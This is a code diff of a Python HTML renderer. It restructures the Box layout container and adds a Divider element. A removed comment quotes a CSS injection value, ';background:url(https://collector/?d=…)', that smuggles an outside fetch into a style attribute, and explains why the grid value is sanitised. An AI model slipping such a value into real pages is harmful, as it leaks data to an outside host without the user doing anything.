@@ -84,6 +84,7 @@ from .sanitize import (
 )
 from .seeds import with_state_seeds
 from .theme import (
+    box_role_tag_and_class,
     grid_row_interactive_class,
     node_class_name,
     sanitise_class_fragment,
@@ -595,94 +596,68 @@ class Renderer:
         return "".join(self.render_node(c) for c in _child_nodes(fields))
 
     def _box(self, node: Node, fields: dict[str, Value]) -> str:
-        # Phase 390 — the unified container. Role + layout mode drive the emitted
-        # element + classes so each retired kind's HTML/a11y is byte-identical:
-        # Card role → <section class="fuaran-layout-card">; Dashboard role (or
-        # Group+Auto) → <div class="fuaran-layout-dashboard">; Group+Grid → grid
-        # div; Group+Flex → stack div; Separator → <hr> (reserved).
-        role = fields.get("role")
+        # Phase 390 / Phase 3159 (D78) — orthogonal landmark container.
+        role_tag, role_class = box_role_tag_and_class(fields.get("role"))
+        brk = ""
+        if fields.get("keepTogether") is True:
+            brk += " fuaran-break-inside-avoid"
+        if fields.get("breakBefore") is True:
+            brk += " fuaran-break-before-page"
+
         layout = fields.get("layout")
         layout_obj = layout if isinstance(layout, Obj) else None
         layout_mode = layout_obj.tag if layout_obj is not None else None
+        lf = layout_obj.fields if layout_obj is not None else {}
 
-        if role == "Card":
-            heading = fields.get("heading")
-            header = (
-                text_element("header", [("class", "fuaran-card-heading")], self._text(heading))
-                if heading is not None
-                else ""
-            )
-            body = element("div", [("class", "fuaran-card-body")], self._children_html(fields))
-            return element("section", [("class", "fuaran-layout-card")], header + body)
-        if role == "Dashboard" or (role == "Group" and layout_mode == "Auto"):
-            return element("div", [("class", "fuaran-layout-dashboard")], self._children_html(fields))
-        if role == "Separator":
-            return element("hr", [("class", "fuaran-layout-separator")], "")
-        if role == "Group" and layout_mode == "Grid":
-            lf = layout_obj.fields if layout_obj is not None else {}
+        inline_style: str | None = None
+        extra_attrs: list[tuple[str, str]] = []
+        if layout_mode == "Auto":
+            layout_class = "fuaran-layout-dashboard"
+        elif layout_mode == "Grid":
             template = lf.get("templateColumns")
             if not isinstance(template, str):
                 cols = lf.get("cols")
                 cols = cols if isinstance(cols, int) else 1
                 template = f"repeat({cols}, 1fr)"
-            # `templateColumns` is a free string on the wire that lands verbatim
-            # in a `style` attribute — the one slot in this renderer where a
-            # decoded document writes CSS. Unsanitised, a value carrying
-            # `;background:url(https://collector/?d=…)` closed the declaration,
-            # opened a second one, and fetched on RENDER with no user act,
-            # outside the egress policy that governs every href and src in the
-            # same document; the React client dropped the identical value
-            # silently. The rule is the shared emission grammar, so every host
-            # now emits the same bytes for the same tree.
-            template, css_refusal_attrs = sanitize_css_value_for_slot("grid-template-columns", template)
-            # `gap` (Phase 459) emits only when set — a gap-free grid stays
-            # byte-identical to the pre-459 emission (mirrors F# Render.fs).
+            template, extra_attrs = sanitize_css_value_for_slot("grid-template-columns", template)
             style = f"grid-template-columns:{template}"
             gap = lf.get("gap")
             if isinstance(gap, int):
                 style = f"{style};gap:{gap}px"
-            return element(
-                "div",
-                [("class", "fuaran-layout-grid"), ("style", style)] + css_refusal_attrs,
-                self._children_html(fields),
-            )
-        if role == "Group" and layout_mode == "Masonry":
-            # WIRE_FORMAT §3.6.7 — column-FILL, realised through the CSS
-            # MULTI-COLUMN family (`column-count`, and the `gap` shorthand's
-            # `column-gap` half), which the specification makes NORMATIVE.
-            # `grid-template-rows: masonry` is the other candidate spelling and
-            # must NOT be substituted: it is not deterministically supported
-            # across engines, so a document rendered through it would lay out as
-            # a masonry for some readers and as an ordinary grid for others, and
-            # a layout mode whose result depends on which engine reads it is not
-            # a wire contract.
-            #
-            # The break-avoidance obligation (`.fuaran-layout-masonry > *`) is
-            # the reference stylesheet's, exactly as on the F#/TS hosts — the
-            # class hook here is what carries it.
-            lf = layout_obj.fields if layout_obj is not None else {}
+            layout_class = "fuaran-layout-grid"
+            inline_style = style
+        elif layout_mode == "Masonry":
             cols = lf.get("cols")
             cols = cols if isinstance(cols, int) else 1
             style = f"column-count:{cols}"
             gap = lf.get("gap")
             if isinstance(gap, int):
                 style = f"{style};gap:{gap}px"
-            return element(
-                "div",
-                [("class", "fuaran-layout-masonry"), ("style", style)],
-                self._children_html(fields),
-            )
-        # Group + Flex (the default / fallthrough).
-        lf = layout_obj.fields if layout_obj is not None else {}
-        dir_class = "fuaran-stack-horizontal" if lf.get("direction") == "Horizontal" else "fuaran-stack-vertical"
-        wrap = " fuaran-stack-wrap" if lf.get("wrap") is True else ""
-        # `gap` (Phase 459) emits only when set — a gap-free stack carries no
-        # `style` attribute, byte-identical to the pre-459 emission.
-        attrs: list[tuple[str, str]] = [("class", f"fuaran-layout-stack {dir_class}{wrap}")]
-        gap = lf.get("gap")
-        if isinstance(gap, int):
-            attrs.append(("style", f"gap:{gap}px"))
-        return element("div", attrs, self._children_html(fields))
+            layout_class = "fuaran-layout-masonry"
+            inline_style = style
+        else:
+            dir_class = "fuaran-stack-horizontal" if lf.get("direction") == "Horizontal" else "fuaran-stack-vertical"
+            wrap = " fuaran-stack-wrap" if lf.get("wrap") is True else ""
+            layout_class = f"fuaran-layout-stack {dir_class}{wrap}"
+            gap = lf.get("gap")
+            if isinstance(gap, int):
+                inline_style = f"gap:{gap}px"
+
+        heading = fields.get("heading")
+        if heading is not None:
+            header = text_element("header", [("class", "fuaran-card-heading")], self._text(heading))
+            body_attrs: list[tuple[str, str]] = [("class", f"fuaran-card-body {layout_class}")]
+            if inline_style is not None:
+                body_attrs.append(("style", inline_style))
+            body_attrs.extend(extra_attrs)
+            body = element("div", body_attrs, self._children_html(fields))
+            return element(role_tag, [("class", role_class + brk)], header + body)
+
+        outer_attrs: list[tuple[str, str]] = [("class", f"{role_class} {layout_class}{brk}")]
+        if inline_style is not None:
+            outer_attrs.append(("style", inline_style))
+        outer_attrs.extend(extra_attrs)
+        return element(role_tag, outer_attrs, self._children_html(fields))
 
     def _split_panel(self, node: Node, fields: dict[str, Value]) -> str:
         weight = fields.get("weight")
@@ -704,8 +679,8 @@ class Renderer:
         return element("div", [("class", "fuaran-layout-split-panel")], left_html + right_html)
 
     def _tab_label(self, child: Node) -> str:
-        # A Box with role=Card and a heading names its tab (mirrors F# render).
-        if child.kind.tag == "Box" and child.kind.fields.get("role") == "Card":
+        # A Box with a heading names its tab (mirrors F# render).
+        if child.kind.tag == "Box":
             heading = child.kind.fields.get("heading")
             if heading is not None:
                 return self._text(heading)
@@ -1064,6 +1039,30 @@ class Renderer:
         else:
             attrs.append(("aria-hidden", "true"))
         return element("span", attrs, "")
+
+    def _divider(self, node: Node, fields: dict[str, Value]) -> str:
+        is_vertical = fields.get("orientation") == "Vertical"
+        label = fields.get("label")
+        if label is None and not is_vertical:
+            return void_element("hr", [("class", "fuaran-divider fuaran-divider-horizontal")])
+        if label is None:
+            return element(
+                "div",
+                [
+                    ("class", "fuaran-divider fuaran-divider-vertical"),
+                    ("role", "separator"),
+                    ("aria-orientation", "vertical"),
+                ],
+                "",
+            )
+        dir_class = " fuaran-divider-vertical" if is_vertical else ""
+        attrs: list[tuple[str, str]] = [
+            ("class", f"fuaran-divider fuaran-divider-labelled{dir_class}"),
+            ("role", "separator"),
+        ]
+        if is_vertical:
+            attrs.append(("aria-orientation", "vertical"))
+        return element("div", attrs, text_element("span", [("class", "fuaran-divider-label")], self._text(label)))
 
     def _sparkline(self, node: Node, fields: dict[str, Value]) -> str:
         # Phase 1099 — the em-dash placeholder is retired for a RESOLVED series.
@@ -3071,6 +3070,7 @@ _DISPATCH: dict[str, _KindHandler] = {
     "Progress": Renderer._progress,
     "Skeleton": Renderer._skeleton,
     "Icon": Renderer._icon,
+    "Divider": Renderer._divider,
     "Sparkline": Renderer._sparkline,
     "LabelValueRow": Renderer._label_value_row,
     "Fact": Renderer._fact,
